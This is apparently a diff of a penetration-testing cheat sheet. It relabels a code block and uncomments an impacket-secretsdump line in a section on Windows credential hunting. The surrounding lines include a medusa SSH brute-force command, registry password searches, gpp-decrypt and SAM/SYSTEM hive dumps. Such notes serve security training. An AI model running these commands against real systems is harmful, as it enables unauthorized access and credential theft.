@@ -52,7 +52,7 @@ medusa -h TARGET -u admin -P rockyou.txt -M ssh
 
 ## 12.3 Credential Hunting — Windows
 
-```powershell
+```bash
 # Registry passwords
 reg query HKLM /f password /t REG_SZ /s
 reg query HKCU /f password /t REG_SZ /s
@@ -74,7 +74,8 @@ gpp-decrypt 'CPASSWORD_VALUE'
 # SAM dump (requires SYSTEM)
 reg save HKLM\SAM C:\Temp\SAM
 reg save HKLM\SYSTEM C:\Temp\SYSTEM
-# From Kali: impacket-secretsdump -sam SAM -system SYSTEM LOCAL
+# From Kali: 
+impacket-secretsdump -sam SAM -system SYSTEM LOCAL
 ```
 
 ## 12.4 Credential Hunting — Linux
